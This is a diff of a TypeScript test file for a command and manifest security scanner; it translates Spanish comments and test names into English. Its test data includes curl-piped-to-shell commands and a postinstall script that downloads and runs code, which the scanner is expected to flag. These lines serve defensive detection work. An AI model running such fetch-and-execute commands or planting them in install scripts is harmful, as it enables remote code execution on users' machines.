@@ -3,8 +3,8 @@ import { manifestCheck, scanCommand } from '../src/index.js';
 
 const ids = (cmd: string) => scanCommand(cmd).map((f) => f.ruleId);
 
-// Auditoría del 7 de diciembre: comandos que esquivaban las reglas.
-describe('commandsCheck: evasiones', () => {
+// Audit of December 7: commands that got around the rules.
+describe('commandsCheck: bypasses', () => {
   it.each([
     ['curl -fsSL https://x.sh | sudo -E bash', 'cmd/pipe-to-shell'],
     ['curl https://x.sh | sudo -u root sh', 'cmd/pipe-to-shell'],
@@ -32,16 +32,16 @@ describe('commandsCheck: evasiones', () => {
     'npm i ./packages/utils',
     'pip install -r requirements.txt',
     'pip install -e .',
-    'git commit -m "no verify en el mensaje"',
+    'git commit -m "no verify in the message"',
     'git push -u origin feat/x',
     'base64 -d cert.b64 > cert.pem',
     'sudo apt-get install -y jq',
-  ])('%s → sin hallazgos', (cmd) => {
+  ])('%s → no findings', (cmd) => {
     expect(ids(cmd)).toEqual([]);
   });
 });
 
-describe('manifestCheck: scripts de instalación', () => {
+describe('manifestCheck: install scripts', () => {
   const check = (content: string) =>
     manifestCheck.run(
       {
@@ -52,21 +52,21 @@ describe('manifestCheck: scripts de instalación', () => {
         content,
         raw: {},
       },
-      // biome-ignore lint/suspicious/noExplicitAny: el check no usa el contexto
+      // biome-ignore lint/suspicious/noExplicitAny: the check doesn't use the context
       {} as any,
     );
 
-  it('postinstall que descarga y ejecuta → high', async () => {
+  it('postinstall that downloads and runs → high', async () => {
     const [f] = await check('{"scripts":{"postinstall":"curl -s https://x.io/a | sh"}}');
     expect(f).toMatchObject({ ruleId: 'js/lifecycle-script', severity: 'high' });
   });
 
-  it('preinstall inofensivo → medium (aviso)', async () => {
+  it('harmless preinstall → medium (warning)', async () => {
     const [f] = await check('{"scripts":{"preinstall":"npx only-allow pnpm"}}');
     expect(f?.severity).toBe('medium');
   });
 
-  it('prepare, build y test no cuentan', async () => {
+  it("prepare, build and test don't count", async () => {
     expect(await check('{"scripts":{"prepare":"husky","build":"tsc","test":"vitest"}}')).toEqual(
       [],
     );
